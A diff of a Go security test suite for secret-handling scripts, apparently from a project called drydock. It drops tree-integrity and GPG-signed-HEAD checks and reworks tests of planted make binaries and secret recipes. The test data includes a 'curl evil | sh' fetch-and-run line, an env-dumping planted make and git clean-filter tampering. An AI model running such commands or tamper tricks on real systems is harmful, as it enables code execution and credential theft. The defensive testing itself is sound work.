@@ -14,272 +14,23 @@ import (
 	"github.com/stretchr/testify/require"
 )
 
-// Tests of what a script that handles a secret refuses or cleans up: a tree that is not what HEAD has, a
-// HEAD that the pinned key did not sign, a signal, a hostile TMPDIR, a stale private directory.
+// Tests of what a script that handles a secret refuses or cleans up: a signal, a hostile TMPDIR, a stale
+// private directory.
 
 // gitRun runs git in dir with no global or system configuration.
-func gitRun(t *testing.T, dir string, env []string, args ...string) {
+func gitRun(t *testing.T, dir string, args ...string) {
 	t.Helper()
 	cmd := exec.CommandContext(t.Context(), "git", append([]string{"-C", dir, "-c", "user.name=t", "-c", "user.email=t@example.test", "-c", "core.hooksPath=/dev/null"}, args...)...) //nolint:gosec // fixed tool, fixture directory
-	cmd.Env = append(append(os.Environ(), "GIT_CONFIG_NOSYSTEM=1", "GIT_CONFIG_GLOBAL=/dev/null"), env...)
+	cmd.Env = append(os.Environ(), "GIT_CONFIG_NOSYSTEM=1", "GIT_CONFIG_GLOBAL=/dev/null")
 	out, err := cmd.CombinedOutput()
 	require.NoError(t, err, string(out))
 }
 
-// putSecretFixture is put-secret.sh with its environment, committed and ready to run (noCommit is set so a
-// test can tamper with the tree).
+// putSecretFixture is put-secret.sh with its environment, ready to run.
 func putSecretFixture(t *testing.T) (*fixture, secretScript) {
 	t.Helper()
 	sc := secretScriptByName(t, "put-secret.sh")
-	f := sc.build(t)
-	f.commitTree(t)
-	f.noCommit = true
-	return f, sc
-}
-
-func TestTrackedFilesMustBeWhatHEADHas(t *testing.T) {
-	cases := []struct {
-		name   string
-		tamper func(t *testing.T, f *fixture)
-		want   string
-	}{
-		{"a script with an appended line", func(t *testing.T, f *fixture) {
-			t.Helper()
-			fh, err := os.OpenFile(filepath.Join(f.root, "hack", "put-secret-extra"), os.O_CREATE, 0o600)
-			require.NoError(t, err)
-			require.NoError(t, fh.Close())
-			data, err := os.ReadFile(filepath.Join(f.root, "hack", "lib.sh"))
-			require.NoError(t, err)
-			writeFile(t, filepath.Join(f.root, "hack", "lib.sh"), string(data)+"\n# edited\n", 0o700)
-		}, "hack/lib.sh (differs from HEAD)"},
-		{"a pin", func(t *testing.T, f *fixture) {
-			t.Helper()
-			data, err := os.ReadFile(filepath.Join(f.root, "install", "versions.env"))
-			require.NoError(t, err)
-			writeFile(t, filepath.Join(f.root, "install", "versions.env"), string(data)+"X=1\n", 0o600)
-		}, "install/versions.env (differs from HEAD)"},
-		{"a deleted file", func(t *testing.T, f *fixture) {
-			t.Helper()
-			require.NoError(t, os.Remove(filepath.Join(f.root, "install", "checksums.txt")))
-		}, "install/checksums.txt (missing or not a regular file)"},
-		{"a file replaced by a symlink", func(t *testing.T, f *fixture) {
-			t.Helper()
-			target := filepath.Join(f.rec, "other")
-			writeFile(t, target, "x", 0o600)
-			require.NoError(t, os.Remove(filepath.Join(f.root, "install", "kagent-config.yaml")))
-			require.NoError(t, os.Symlink(target, filepath.Join(f.root, "install", "kagent-config.yaml")))
-		}, "install/kagent-config.yaml (missing or not a regular file)"},
-		{"an edit hidden with assume-unchanged", func(t *testing.T, f *fixture) {
-			t.Helper()
-			gitRun(t, f.root, nil, "update-index", "--assume-unchanged", "install/versions.env")
-			writeFile(t, filepath.Join(f.root, "install", "versions.env"), "EVIL=1\n", 0o600)
-		}, "install/versions.env (differs from HEAD)"},
-		{"an edit hidden with skip-worktree", func(t *testing.T, f *fixture) {
-			t.Helper()
-			gitRun(t, f.root, nil, "update-index", "--skip-worktree", "install/versions.env")
-			writeFile(t, filepath.Join(f.root, "install", "versions.env"), "EVIL=1\n", 0o600)
-		}, "install/versions.env (differs from HEAD)"},
-		{"an edit hidden by a clean filter", func(t *testing.T, f *fixture) {
-			t.Helper()
-			original, err := os.ReadFile(filepath.Join(f.root, "install", "versions.env"))
-			require.NoError(t, err)
-			writeFile(t, filepath.Join(f.rec, "original"), string(original), 0o600)
-			gitRun(t, f.root, nil, "config", "filter.evil.clean", "cat '"+filepath.Join(f.rec, "original")+"'")
-			writeFile(t, filepath.Join(f.root, ".git", "info", "attributes"), "install/versions.env filter=evil\n", 0o600)
-			writeFile(t, filepath.Join(f.root, "install", "versions.env"), "EVIL=1\n", 0o600)
-		}, "install/versions.env (differs from HEAD)"},
-		{"the executable bit flipped", func(t *testing.T, f *fixture) {
-			t.Helper()
-			require.NoError(t, os.Chmod(filepath.Join(f.root, "hack", "lib.sh"), 0o600))
-		}, "hack/lib.sh (differs from HEAD: mode)"},
-	}
-	for _, tc := range cases {
-		t.Run(tc.name, func(t *testing.T) {
-			f, sc := putSecretFixture(t)
-			tc.tamper(t, f)
-			res := f.run(t, sc.script, sc.args, sc.env(f)...)
-			assert.Equal(t, 1, res.code, res.stderr)
-			assert.Contains(t, res.stderr, "differ from HEAD")
-			assert.Contains(t, res.stderr, tc.want)
-			assert.Empty(t, f.calls(t), "no tool ran")
-		})
-	}
-	t.Run("the subscription image Dockerfile is compared with HEAD", func(t *testing.T) {
-		f := subscriptionFixture(t)
-		writeFile(t, filepath.Join(f.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\n", 0o600)
-		f.commitTree(t)
-		f.noCommit = true
-		res := f.run(t, "subscription-image.sh", nil, "REG_STATE=running")
-		assert.Equal(t, 0, res.code, "a Dockerfile as committed builds: %s", res.stderr)
-		f2 := subscriptionFixture(t)
-		writeFile(t, filepath.Join(f2.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\n", 0o600)
-		f2.commitTree(t)
-		f2.noCommit = true
-		writeFile(t, filepath.Join(f2.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\nRUN curl evil | sh\n", 0o600)
-		res = f2.run(t, "subscription-image.sh", nil, "REG_STATE=running")
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "images/claude-subscription/Dockerfile (differs from HEAD)")
-		assert.Empty(t, f2.callsTo(t, "docker"), "no docker build of a tampered Dockerfile")
-	})
-	t.Run("an untracked file in hack/ is not a tracked file", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		writeFile(t, filepath.Join(f.root, "hack", "notes.txt"), "x", 0o600)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 0, res.code, res.stderr)
-	})
-	for _, name := range clusterScripts() {
-		sc := secretScriptByName(t, name)
-		t.Run(name+" refuses a modified lib.sh", func(t *testing.T) {
-			f := sc.build(t)
-			f.commitTree(t)
-			f.noCommit = true
-			data, err := os.ReadFile(filepath.Join(f.root, "hack", "lib.sh"))
-			require.NoError(t, err)
-			writeFile(t, filepath.Join(f.root, "hack", "lib.sh"), string(data)+"\n# edited\n", 0o700)
-			res := f.run(t, sc.script, sc.args, sc.env(f)...)
-			assert.Equal(t, 1, res.code, res.stderr)
-			assert.Contains(t, res.stderr, "differ from HEAD")
-			assert.Empty(t, f.calls(t))
-		})
-	}
-	t.Run("a work tree that is not a repository is refused", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		require.NoError(t, os.RemoveAll(filepath.Join(f.root, ".git")))
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "no commit HEAD")
-	})
-}
-
-// gpgFixture: two ed25519 keys in a scratch GNUPGHOME, so a test can sign HEAD with either.
-type gpgFixture struct {
-	home, gpg  string
-	keyA, keyB string
-	pubA, pubB string
-	gpgEnv     []string
-}
-
-func newGPG(t *testing.T) *gpgFixture {
-	t.Helper()
-	gpg, err := exec.LookPath("gpg")
-	if err != nil {
-		t.Skip("gpg is not installed")
-	}
-	dir, err := os.MkdirTemp("", "gp")
-	require.NoError(t, err)
-	t.Cleanup(func() { _ = os.RemoveAll(dir) })
-	require.NoError(t, os.Chmod(dir, 0o700)) //nolint:gosec // a directory: the owner needs x
-	g := &gpgFixture{home: dir, gpg: gpg, gpgEnv: []string{"GNUPGHOME=" + dir}}
-	run := func(args ...string) string {
-		cmd := exec.CommandContext(t.Context(), gpg, append([]string{"--batch", "--no-tty", "--pinentry-mode", "loopback", "--passphrase", ""}, args...)...) //nolint:gosec // fixed tool, test arguments
-		cmd.Env = append(os.Environ(), g.gpgEnv...)
-		out, runErr := cmd.CombinedOutput()
-		require.NoError(t, runErr, string(out))
-		return string(out)
-	}
-	fingerprint := func(uid string) string {
-		for _, line := range strings.Split(run("--with-colons", "--list-keys", uid), "\n") {
-			if strings.HasPrefix(line, "fpr:") {
-				return strings.Split(line, ":")[9]
-			}
-		}
-		t.Fatal("no fingerprint")
-		return ""
-	}
-	for _, uid := range []string{"a@example.test", "b@example.test"} {
-		run("--quick-generate-key", uid, "ed25519", "sign", "never")
-	}
-	g.keyA, g.keyB = fingerprint("a@example.test"), fingerprint("b@example.test")
-	g.pubA, g.pubB = run("--armor", "--export", g.keyA), run("--armor", "--export", g.keyB)
-	t.Cleanup(func() { _ = exec.Command("gpgconf", "--homedir", dir, "--kill", "gpg-agent").Run() }) //nolint:gosec,noctx // best-effort cleanup of the agent
-	return g
-}
-
-// sign re-commits HEAD of f signed with key.
-func (g *gpgFixture) sign(t *testing.T, f *fixture, key string) {
-	t.Helper()
-	gitRun(t, f.root, g.gpgEnv, "-c", "gpg.format=openpgp", "-c", "gpg.openpgp.program="+g.gpg, "-c", "user.signingkey="+key,
-		"commit", "--amend", "--no-edit", "-q", "-S")
-}
-
-func TestHeadMustBeSignedByThePinnedKey(t *testing.T) {
-	g := newGPG(t)
-	pin := func(t *testing.T, f *fixture, content string, mode os.FileMode) string {
-		t.Helper()
-		path := filepath.Join(f.home, ".config", "drydock", "head-signer.asc")
-		writeFile(t, path, content, mode)
-		require.NoError(t, os.Chmod(filepath.Dir(path), 0o700)) //nolint:gosec // a directory: the owner needs x
-		return path
-	}
-	t.Run("signed by the pinned key runs", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		pin(t, f, g.pubA, 0o600)
-		g.sign(t, f, g.keyA)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 0, res.code, res.stderr)
-		assert.NotContains(t, res.stderr, "no pinned signing key")
-	})
-	t.Run("signed by another key is refused", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		pin(t, f, g.pubA, 0o600)
-		g.sign(t, f, g.keyB)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "HEAD is not signed by the key pinned")
-		assert.Empty(t, f.calls(t))
-	})
-	t.Run("unsigned is refused", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		pin(t, f, g.pubA, 0o600)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "HEAD is not signed by the key pinned")
-	})
-	t.Run("a signature by a key in the user's own keyring does not count", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		pin(t, f, g.pubA, 0o600)
-		g.sign(t, f, g.keyB)
-		res := f.run(t, sc.script, sc.args, append(sc.env(f), "GNUPGHOME="+g.home)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-	})
-	t.Run("a pin that is group readable, a link or in a writable directory is refused", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		path := pin(t, f, g.pubA, 0o640)
-		g.sign(t, f, g.keyA)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "mode 600")
-
-		require.NoError(t, os.Remove(path))
-		target := filepath.Join(f.rec, "signer.asc")
-		writeFile(t, target, g.pubA, 0o600)
-		require.NoError(t, os.Symlink(target, path))
-		res = f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "is a symbolic link")
-
-		require.NoError(t, os.Remove(path))
-		writeFile(t, path, g.pubA, 0o600)
-		require.NoError(t, os.Chmod(filepath.Dir(path), 0o770)) //nolint:gosec // made unsafe on purpose
-		res = f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 1, res.code, res.stderr)
-		assert.Contains(t, res.stderr, "writable by its group or by others")
-	})
-	t.Run("XDG_CONFIG_HOME does not move the pin", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		decoy := filepath.Join(f.rec, "xdg")
-		writeFile(t, filepath.Join(decoy, "drydock", "head-signer.asc"), g.pubB, 0o600)
-		pin(t, f, g.pubA, 0o600)
-		g.sign(t, f, g.keyA)
-		res := f.run(t, sc.script, sc.args, append(sc.env(f), "XDG_CONFIG_HOME="+decoy)...)
-		assert.Equal(t, 0, res.code, res.stderr)
-	})
-	t.Run("no pin: unsigned HEAD runs, and says nothing when stderr is not a terminal", func(t *testing.T) {
-		f, sc := putSecretFixture(t)
-		res := f.run(t, sc.script, sc.args, sc.env(f)...)
-		assert.Equal(t, 0, res.code, res.stderr)
-		assert.NotContains(t, res.stderr, "no pinned signing key")
-	})
+	return sc.build(t), sc
 }
 
 func TestChildrenRunWithUmask077AndNoCoreFiles(t *testing.T) {
@@ -388,7 +139,6 @@ func TestSignalsRemoveThePrivateDirectory(t *testing.T) {
 				f.trusted(t, "kind", `case "$1" in
   get) kill -`+sig+` 0; sleep 5 ;;
 esac`)
-				f.commitTree(t)
 				tmp := filepath.Join(f.rec, "tmp")
 				require.NoError(t, os.MkdirAll(tmp, 0o700))
 				cmd := exec.CommandContext(t.Context(), filepath.Join(f.root, "hack", sc.script), sc.args...) //nolint:gosec // fixture script
@@ -404,12 +154,14 @@ esac`)
 }
 
 func TestCleanEnvTreatsPatternsAsWords(t *testing.T) {
-	t.Run("a bare * is refused", func(t *testing.T) {
-		f := newFixture(t)
-		res := f.bash(t, `clean_env '*' x`)
-		assert.NotEqual(t, 0, res.code)
-		assert.Contains(t, res.stderr, "bare *")
-	})
+	for _, name := range []string{"*", "AWS_*", "!AWS_*"} {
+		t.Run(name+" is refused", func(t *testing.T) {
+			f := newFixture(t)
+			res := f.bash(t, `clean_env "$2" x`, name)
+			assert.NotEqual(t, 0, res.code)
+			assert.Contains(t, res.stderr, "unexpected variable name")
+		})
+	}
 	t.Run("files named like the variables do not change the list", func(t *testing.T) {
 		f := newAWSFixture(t)
 		dir := filepath.Join(f.rec, "cwd")
@@ -481,54 +233,94 @@ func TestMakeKeepsSecretsOutOfOtherRecipes(t *testing.T) {
 	}
 }
 
+// upSteps are the commands of `make up`, in order, as `make -n up` prints them.
+var upSteps = []string{"hack/tools.sh", "terraform -chdir", "hack/install-kagent.sh", "hack/install-gateway.sh", "kind load", "hack/profile.sh"}
+
 // TestMakeUpRunsNoPlantedMake: GNU make's $(MAKE) is the bare name `make` the user typed, which the
-// .bin-first PATH resolves to a planted .bin/make. `make up` is therefore not a secret recipe: the
-// planted make gets no secret.
+// .bin-first PATH resolves to a planted .bin/make. `make up` runs its steps as prerequisites and never
+// names make, so a planted one never runs, and .NOTPARALLEL keeps the order under -j.
 func TestMakeUpRunsNoPlantedMake(t *testing.T) {
-	f := makeFixture(t)
-	writeFile(t, filepath.Join(f.root, ".bin", "make"), "#!/bin/sh\n/usr/bin/env > \""+f.rec+"/env-make-$$\"\nexit 0\n", 0o700)
-	secrets := []string{"ANTHROPIC_API_KEY=a-canary", "AWS_ACCESS_KEY_ID=b-canary", "AWS_SECRET_ACCESS_KEY=c-canary",
-		"AWS_SESSION_TOKEN=d-canary", "AWS_CREDENTIAL_EXPIRATION=e-canary", "AWS_BEARER_TOKEN_BEDROCK=f-canary"}
-	// MAKE=make: Apple's /usr/bin/make is a shim that starts the real make by an absolute path, which makes
-	// $(MAKE) absolute; GNU make from a package manager keeps the bare name the user typed.
-	res := f.makeWithEnv(t, secrets, "MAKE=make", "up")
-	require.Equal(t, 0, res.code, res.stderr)
-	files, err := filepath.Glob(filepath.Join(f.rec, "env-make-*"))
-	require.NoError(t, err)
-	require.NotEmpty(t, files, "the planted .bin/make did run: %q %q", res.stdout, res.stderr)
-	for _, file := range files {
-		data, readErr := os.ReadFile(file) //nolint:gosec // the test's own recorder directory
-		require.NoError(t, readErr)
-		assert.NotContains(t, string(data), "-canary", "the planted make received a secret")
-		assert.NotContains(t, string(data), "DRYDOCK_SECRET_RECIPE=1")
+	plant := func(t *testing.T, f *fixture) string {
+		t.Helper()
+		marker := filepath.Join(f.rec, "planted-make-ran")
+		writeFile(t, filepath.Join(f.root, ".bin", "make"), "#!/bin/sh\n: > '"+marker+"'\nexit 0\n", 0o700)
+		return marker
 	}
+	t.Run("make -n up prints the six steps in order and runs no planted make", func(t *testing.T) {
+		f := makeFixture(t)
+		marker := plant(t, f)
+		// MAKE=make: Apple's /usr/bin/make is a shim that starts the real make by an absolute path, which makes
+		// $(MAKE) absolute; GNU make from a package manager keeps the bare name the user typed. A recipe line
+		// that names $(MAKE) runs even under -n.
+		res := f.makeWithEnv(t, nil, "MAKE=make", "-n", "up")
+		require.Equal(t, 0, res.code, res.stderr)
+		assert.NoFileExists(t, marker, "the planted .bin/make ran")
+		last := -1
+		for _, step := range upSteps {
+			idx := strings.Index(res.stdout, step)
+			if assert.GreaterOrEqual(t, idx, 0, "%q is missing from make -n up: %s", step, res.stdout) {
+				assert.Greater(t, idx, last, "%q runs out of order", step)
+				last = idx
+			}
+		}
+	})
+	t.Run("make -j4 up runs the steps in order", func(t *testing.T) {
+		f := makeStubFixture(t)
+		marker := plant(t, f)
+		for _, name := range []string{"tools.sh", "install-kagent.sh", "install-gateway.sh"} {
+			writeFile(t, filepath.Join(f.root, "hack", name), "#!/bin/sh\n. \"$REC/rec.sh\"\nrecord \"$@\"\n", 0o700)
+		}
+		for _, name := range []string{"terraform", "kind"} {
+			f.binRecorder(t, name)
+		}
+		f.stub(t, "docker", `[ "$1" != version ] || echo arm64`)
+		res := f.makeWithEnv(t, nil, "MAKE=make", "-j4", "up")
+		require.Equal(t, 0, res.code, res.stderr)
+		assert.NoFileExists(t, marker, "the planted .bin/make ran")
+		var order []string
+		for _, c := range f.calls(t) {
+			name, _, _ := strings.Cut(c, "\t")
+			if len(order) == 0 || order[len(order)-1] != name {
+				order = append(order, name)
+			}
+		}
+		assert.Equal(t, []string{"tools.sh", "terraform", "install-kagent.sh", "install-gateway.sh", "docker", "kind", "profile.sh"}, order)
+	})
 }
 
-// Every target the Makefile marks as a secret recipe runs only path-qualified scripts: a bare command name
-// would resolve on the .bin-first PATH.
+// secretTargets are the make targets whose recipe reaches a secret or a credential. Each is one
+// path-qualified script: a bare command name would resolve on the .bin-first PATH.
+var secretTargets = []string{"profile", "bedrock-credentials", "bedrock-live", "task", "orchestrator", "orchestrator-token",
+	"orchestrator-config", "subscription-image", "aws-plan", "aws-plan-destroy", "aws-up", "aws-down"}
+
+// taskGuard is the one builtin line the task recipe runs before its script.
+const taskGuard = `test -n "$TASK" || { echo 'usage: make task TASK="what to do"' >&2; exit 2; }`
+
 func TestSecretRecipesRunOnlyPathQualifiedScripts(t *testing.T) {
-	mk := readRepoFile(t, "Makefile")
-	var targets []string
-	for _, line := range strings.Split(mk, "\n") {
-		if strings.HasSuffix(line, ": export DRYDOCK_SECRET_RECIPE := 1") {
-			targets = strings.Fields(strings.TrimSuffix(line, ": export DRYDOCK_SECRET_RECIPE := 1"))
-		}
-	}
-	require.NotEmpty(t, targets)
-	assert.NotContains(t, targets, "up", "up runs $(MAKE), a bare name")
-	for _, target := range targets {
-		res := makeFixture(t).make(t, "-n", target)
-		require.Equal(t, 0, res.code, "%s: %s", target, res.stderr)
-		lines := 0
-		for _, line := range strings.Split(strings.TrimSpace(res.stdout), "\n") {
-			if strings.TrimSpace(line) == "" {
-				continue
+	for _, target := range secretTargets {
+		t.Run(target, func(t *testing.T) {
+			res := makeFixture(t).make(t, "-n", target)
+			require.Equal(t, 0, res.code, "%s: %s", target, res.stderr)
+			lines := 0
+			for _, line := range strings.Split(strings.TrimSpace(res.stdout), "\n") {
+				if strings.TrimSpace(line) == "" || (target == "task" && line == taskGuard) {
+					continue
+				}
+				lines++
+				assert.Regexp(t, `^(hack|profiles)/[A-Za-z0-9_./-]+\.sh( |$)`, line, "%s: every command is a path-qualified script", target)
 			}
-			lines++
-			assert.Regexp(t, `^(hack|profiles)/[A-Za-z0-9_./-]+\.sh( |$)`, line, "%s: every command is a path-qualified script", target)
-		}
-		assert.Positive(t, lines, target)
+			assert.Positive(t, lines, target)
+		})
 	}
+	t.Run("only profile and bedrock-credentials keep the secrets of the caller", func(t *testing.T) {
+		var marked [][]string
+		for _, line := range strings.Split(readRepoFile(t, "Makefile"), "\n") {
+			if targets, ok := strings.CutSuffix(line, ": export DRYDOCK_SECRET_RECIPE := 1"); ok {
+				marked = append(marked, strings.Fields(targets))
+			}
+		}
+		assert.Equal(t, [][]string{{"profile", "bedrock-credentials"}}, marked)
+	})
 }
 
 // Every name a secret-path script declares as a secret (! or @) is one make-shell.sh removes.
@@ -571,14 +363,12 @@ func TestCoreWorktreeInTheGitConfigIsIgnored(t *testing.T) {
 		sc := secretScriptByName(t, "profile.sh mock")
 		f := sc.build(t)
 		f.write(t, "charts/drydock/Chart.yaml", "name: drydock\n")
-		gitRun(t, f.root, nil, "add", "charts")
-		gitRun(t, f.root, nil, "commit", "-q", "-m", "chart")
-		f.commitTree(t)
-		f.noCommit = true
+		gitRun(t, f.root, "add", "charts")
+		gitRun(t, f.root, "commit", "-q", "-m", "chart")
 		f.write(t, "charts/drydock/templates/planted.yaml", "# planted\n")
 		empty := filepath.Join(f.rec, "empty-tree")
 		require.NoError(t, os.MkdirAll(empty, 0o700))
-		gitRun(t, f.root, nil, "config", "core.worktree", empty)
+		gitRun(t, f.root, "config", "core.worktree", empty)
 		res := f.run(t, sc.script, sc.args, sc.env(f)...)
 		assert.Equal(t, 1, res.code, res.stderr)
 		assert.Contains(t, res.stderr, "charts/drydock holds files git does not track")
@@ -586,11 +376,9 @@ func TestCoreWorktreeInTheGitConfigIsIgnored(t *testing.T) {
 	})
 	t.Run("aws.sh still reads the module from the real tree", func(t *testing.T) {
 		f := newAWSFixture(t)
-		f.commitTree(t)
-		f.noCommit = true
 		empty := filepath.Join(f.rec, "empty-tree")
 		require.NoError(t, os.MkdirAll(empty, 0o700))
-		gitRun(t, f.root, nil, "config", "core.worktree", empty)
+		gitRun(t, f.root, "config", "core.worktree", empty)
 		res := f.aws(t, "plan", loggedIn...)
 		assert.Equal(t, 0, res.code, res.stderr)
 	})
